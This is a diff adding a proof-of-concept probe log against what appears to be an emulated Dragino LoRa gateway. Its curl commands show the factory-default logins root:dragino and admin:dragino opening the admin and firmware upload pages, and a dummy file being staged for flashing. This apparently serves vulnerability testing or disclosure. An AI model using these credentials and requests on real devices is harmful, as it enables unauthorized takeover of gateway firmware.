@@ -1,0 +1,65 @@
+# 1) no credentials: the CGI area demands HTTP Basic authentication
+[2026-12-28T19:40:33Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 401 Authorization Required
+Connection: close
+Transfer-Encoding: chunked
+WWW-Authenticate: Basic realm="dragino-"
+Content-Type: text/plain
+Authorization Required
+[exit 0] (0.0s)
+# 2) factory default "root:dragino" (Authorization: Basic cm9vdDpkcmFnaW5v) on /cgi-bin/home.has
+[2026-12-28T19:40:33Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic cm9vdDpkcmFnaW5v' http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+content-type: text/html
+[... 474 more lines in 02-root-default-home.stdout]
+[... 3 body lines matching /LoRa Gateway</title>|Firmware Upgrade|logout\.has|Firmware: lgw/ ...]
+<a href="/cgi-bin/system-firmware.has">Firmware Upgrade</a>
+<a href="/cgi-bin/logout.has">Logout</a>
+<span>Firmware: lgw-5.4.1773647212</span>
+[exit 0] (4.3s)
+# 3) factory default "admin:dragino" (Basic YWRtaW46ZHJhZ2lubw==) on the firmware update page
+[2026-12-28T19:40:37Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' \
+    http://127.0.0.1:40147/cgi-bin/system-firmware.has
+HTTP/1.1 200 OK
+Connection: close
+Transfer-Encoding: chunked
+content-type: text/html
+[... 247 more lines in 03-admin-default-firmware.stdout]
+[... 6 body lines matching /<h2>Firmware Update|<form action=|type=file|VALUE="Upload"|Proceed with Flash|VALUE="Proceed"/ ...]
+<h2>Firmware Update</h2>
+<form action="/cgi-bin/system-firmware.has" method=POST enctype="multipart/form-data" >
+<td colspan="2"><input type=file name=uploadfile></td>
+<td colspan="2"><INPUT TYPE="SUBMIT" name="BUTTON" VALUE="Upload"></td>
+<td colspan="5"><h3> Proceed with Flash </h3></td>
+<INPUT TYPE="SUBMIT" name="BUTTON" VALUE="Proceed">
+[exit 0] (0.2s)
+# 4) same default session, form button "Upload" only (NOT "Proceed"): haserl CGI stages the uploaded file as
+#   /tmp/flash.bin in guest RAM (system-firmware.has:11)
+[2026-12-28T19:40:37Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' --form-string BUTTON=Upload -F \
+    'uploadfile=@poc-dummy-upload.bin;filename=poc-dummy-upload.bin' \
+    http://127.0.0.1:40147/cgi-bin/system-firmware.has
+HTTP/1.1 200 OK
+--- raw response body of probe 4 (04-admin-default-upload-dummy.stdout) ---
+You uploaded a file named <b>poc-dummy-upload.bin</b>
+The file is 74
+bytes long.
+The MD5 checksum is: 95b712b4d53ec6b42a48025491d5ad41
+The SHA256 checksum is: 63d0959ce9c87e9765d325c65b092c8e998e15e268a601890a194762366a8b20
+[exit 0] (0.4s)
+# 5) control: wrong password for root (Basic cm9vdDpub3QtdGhlLXBhc3N3b3Jk)
+[2026-12-28T19:40:38Z] $ /usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H \
+    'Connection: close' -H 'Authorization: Basic cm9vdDpub3QtdGhlLXBhc3N3b3Jk' \
+    http://127.0.0.1:40147/cgi-bin/home.has
+HTTP/1.1 401 Authorization Required
+Connection: close
+Transfer-Encoding: chunked
+WWW-Authenticate: Basic realm="dragino-"
+Content-Type: text/plain
+Authorization Required
+[exit 0] (0.0s)
